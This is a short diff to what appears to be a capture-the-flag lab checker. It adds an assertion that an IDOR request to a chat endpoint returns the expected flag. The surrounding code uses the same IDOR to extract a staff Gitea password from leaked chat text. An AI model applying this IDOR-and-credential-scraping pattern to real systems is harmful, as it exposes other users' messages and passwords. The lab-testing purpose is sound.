@@ -116,6 +116,10 @@ def recover_gitea_password(student: requests.Session) -> str:
         params={"chat_users[0]": "1", "chat_users[1]": "2"},
         timeout=15,
     )
+    check(
+        chat.status_code == 200 and FLAGS["chat_idor"] in chat.text,
+        "player retrieves the exact Chat IDOR Flag",
+    )
     match = re.search(r"password for Gitea:\s*([^<\s]+)", chat.text, re.IGNORECASE)
     check(match is not None, "chat IDOR discloses the staff Gitea credential")
     return match.group(1)
